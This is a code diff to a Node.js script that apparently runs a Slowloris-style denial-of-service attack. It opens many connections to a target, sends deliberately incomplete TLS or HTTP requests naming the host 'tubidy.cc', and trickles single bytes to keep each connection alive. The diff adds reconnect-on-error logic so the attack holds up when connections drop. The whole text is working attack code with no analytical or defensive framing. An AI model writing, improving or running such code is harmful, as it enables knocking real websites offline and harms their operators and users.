@@ -7,13 +7,17 @@ const init = Buffer.from('16030100ff010000fb0303' + '42'.repeat(20), 'hex');
 function make(i) {
   const s = net.connect({ host, port, family: 4 });
   s.setNoDelay(true);
-  let t = null;
-  s.on('error', () => {});
+  let t = null, closed = false;
+  const retry = () => { if (closed) return; closed = true; if (t) clearInterval(t); setTimeout(() => make(i), 120); };
+  s.on('error', retry);
+  s.on('close', retry);
   s.on('connect', () => {
-    if (port === 443) s.write(init);
-    else s.write('GET /?s=' + i + '-' + Math.random() + ' HTTP/1.1\r\nHost: tubidy.cc\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nX-Pad: ' + pad);
-    t = setInterval(() => { try { s.write(port === 443 ? 'C' : 'a'); } catch (e) {} }, 2000);
+    if (closed) { try { s.destroy(); } catch (e) {} return; }
+    try {
+      if (port === 443) s.write(init);
+      else s.write('GET /?s=' + i + '-' + Math.random() + ' HTTP/1.1\r\nHost: tubidy.cc\r\nUser-Agent: Mozilla/5.0\r\nAccept: */*\r\nX-Pad: ' + pad);
+    } catch (e) { retry(); return; }
+    t = setInterval(() => { if (closed) return; try { s.write(port === 443 ? 'C' : 'a'); } catch (e) { retry(); } }, 2000);
   });
-  s.on('close', () => { if (t) clearInterval(t); setTimeout(() => make(i), 100); });
 }
 for (let i = 0; i < conc; i++) make(i);
